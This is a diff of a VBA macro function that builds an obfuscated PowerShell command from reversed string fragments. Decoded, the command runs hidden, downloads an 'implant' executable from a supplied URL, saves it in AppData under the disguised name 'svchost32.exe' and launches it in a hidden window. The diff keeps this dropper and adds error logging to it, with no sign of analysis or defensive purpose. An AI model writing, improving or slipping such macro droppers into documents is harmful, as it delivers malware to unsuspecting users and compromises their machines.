@@ -63,7 +63,7 @@ End Sub
 
 Private Function BuildCmd(u As String) As String
     Dim s As String
-    s = StrReverse("lehsrewop") & StrReverse("- neddih w- l") & StrReverse(" c- pon") & StrReverse("pa:vne$=f$""") & StrReverse("\'+atadp") & StrReverse("'exe.23tsohcvs") & StrReverse("-weN(;") & StrReverse("W.teN tcejbO") & StrReverse(".)tneilCbe") & StrReverse("%'(eliFdaolnwoD") & StrReverse("lpmi/%U") & StrReverse(",'exe.tna") & StrReverse("orP-tratS;)f$") & StrReverse(" f$ ssec") & StrReverse("dniW- '%U%'") & StrReverse("lytSwo") & StrReverse("""neddiH e")
+    s = StrReverse("lehsrewop") & StrReverse("- neddih w- l") & StrReverse(" c- pon") & StrReverse("pa:vne$=e$""") & StrReverse("f$;atadp") & StrReverse("3tsohcvs\'+e$=") & StrReverse("'exe.2") & StrReverse("bO-weN({yrt;") & StrReverse("W.teN tcej") & StrReverse("lnwoD.)tneilCbe") & StrReverse("eliFdao") & StrReverse("pmi/%U%'(") & StrReverse(")f$,'exe.tnal") & StrReverse("P-tratS;") & StrReverse("' f$ ssecor") & StrReverse("- '%U%") & StrReverse("ytSwodniW") & StrReverse("tac}neddiH el") & StrReverse("| _${hc") & StrReverse("( eliF-tuO ") & StrReverse("_sp\'+e$") & StrReverse("cnE- )'gol.rre") & StrReverse(" gnido") & StrReverse("""}8ftu")
     s = Replace(s, "%U%", u)
     BuildCmd = s
 End Function
